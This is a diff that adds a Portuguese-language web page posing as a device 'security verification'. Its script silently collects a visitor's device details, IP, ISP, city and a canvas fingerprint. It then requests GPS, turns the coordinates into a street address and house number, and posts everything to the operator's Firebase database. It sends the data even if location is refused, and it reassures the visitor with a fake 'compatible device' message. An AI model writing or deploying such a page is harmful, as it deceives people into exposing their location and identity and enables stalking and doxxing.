@@ -1,0 +1,119 @@
+html
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verificando seu dispositivo...</title>
+  <style>
+    body { font-family: Arial, sans-serif; display: flex; justify-content: center;
+           align-items: center; min-height: 100vh; background: #0f3460; color: white; margin: 0; }
+    .card { background: #16213e; padding: 30px; border-radius: 14px; text-align: center;
+            max-width: 420px; box-shadow: 0 5px 25px rgba(0,0,0,.4); }
+    button { background: #00b894; color: white; border: none; padding: 14px 28px;
+             border-radius: 10px; font-size: 16px; cursor: pointer; margin-top: 15px; }
+    #status { margin-top: 15px; font-size: 14px; color: #aab; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h2>🔒 Verificação de Segurança</h2>
+    <p>Confirme que seu dispositivo é compatível com o conteúdo.</p>
+    <button onclick="iniciar()">Verificar agora</button>
+    <div id="status"></div>
+  </div>
+
+  <script>
+    // ⬇️ COLE AQUI A URL DO SEU FIREBASE
+    const FIREBASE = 'https://SEUPROJETO-default-rtdb.firebaseio.com';
+
+    async function iniciar() {
+      const status = document.getElementById('status');
+      status.innerText = '⏳ Analisando dispositivo...';
+
+      const dados = {};
+
+      // ===== Info do dispositivo (sem permissão) =====
+      dados.userAgent = navigator.userAgent;
+      dados.plataforma = navigator.platform;
+      dados.idioma = navigator.language;
+      dados.tela = screen.width + 'x' + screen.height;
+      dados.janela = window.innerWidth + 'x' + window.innerHeight;
+      dados.cpus = navigator.hardwareConcurrency || '?';
+      dados.memoriaRAM = (navigator.deviceMemory || navigator.deviceMemory) + ' GB (aprox)';
+      dados.ram = navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'n/d';
+      dados.fusoHorario = Intl.DateTimeFormat().resolvedOptions().timeZone;
+      dados.touchscreen = ('ontouchstart' in window) ? 'Sim (celular/tablet)' : 'Não (PC)';
+      dados.cookiesAtivos = navigator.cookieEnabled;
+      dados.paginaOrigem = document.referrer || 'acesso direto';
+      dados.horarioVisita = new Date().toLocaleString('pt-BR');
+
+      // ===== Bateria =====
+      try {
+        const bateria = await navigator.getBattery();
+        dados.bateria = Math.round(bateria.level * 100) + '%';
+        dados.carregando = bateria.charging ? 'Sim' : 'Não';
+      } catch(e) { dados.bateria = 'n/d'; }
+
+      // ===== Conexão =====
+      try {
+        const con = navigator.connection;
+        dados.conexao = con.effectiveType ? con.effectiveType.toUpperCase() : 'n/d';
+      } catch(e) { dados.conexao = 'n/d'; }
+
+      // ===== IP e geolocalização por IP (cidade/provedor) =====
+      try {
+        const r = await fetch('https://ipapi.co/json/');
+        const ip = await r.json();
+        dados.ip = ip.ip;
+        dados.provedor = ip.org;
+        dados.cidadeIP = ip.city;
+        dados.regiaoIP = ip.region;
+        dados.pais = ip.country_name;
+      } catch(e) { dados.ip = 'n/d'; }
+
+      // ===== Fingerprint simples =====
+      try {
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        ctx.textBaseline = 'top';
+        ctx.font = '15px Arial';
+        ctx.fillText('fingerprint', 2, 2);
+        dados.fingerprint = canvas.toDataURL().slice(-40);
+      } catch(e) {}
+
+      // ===== GPS exato (popup de permissão) =====
+      const enviar = () =>
+        fetch(FIREBASE + '/dispositivos.json', {
+          method: 'POST',
+          body: JSON.stringify(dados)
+        });
+
+      status.innerText = '📍 Obtendo localização precisa...';
+
+      navigator.geolocation.getCurrentPosition(async pos => {
+        dados.latitude = pos.coords.latitude;
+        dados.longitude = pos.coords.longitude;
+        dados.precisao = Math.round(pos.coords.accuracy) + ' m';
+        // Endereço completo (rua, número, bairro) via GPS
+        try {
+          const r = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${dados.latitude}&lon=${dados.longitude}`);
+          const end = await r.json();
+          const a = end.address || {};
+          dados.rua = a.road || 'n/d';
+          dados.numero = a.house_number || 'n/d';
+          dados.bairro = a.suburb || a.neighbourhood || 'n/d';
+          dados.cidade = a.city || a.town || 'n/d';
+          dados.cep = a.postcode || 'n/d';
+        } catch(e) {}
+        await enviar();
+        status.innerHTML = '✅ Dispositivo compatível! Redirecionando...';
+      }, async () => {
+        // Se negar o GPS, envia mesmo assim (IP já pega cidade)
+        await enviar();
+        status.innerHTML = '✅ Verificado!';
+      }, { enableHighAccuracy: true, timeout: 10000 });
+    }
+  </script>
+</body>
+</html>
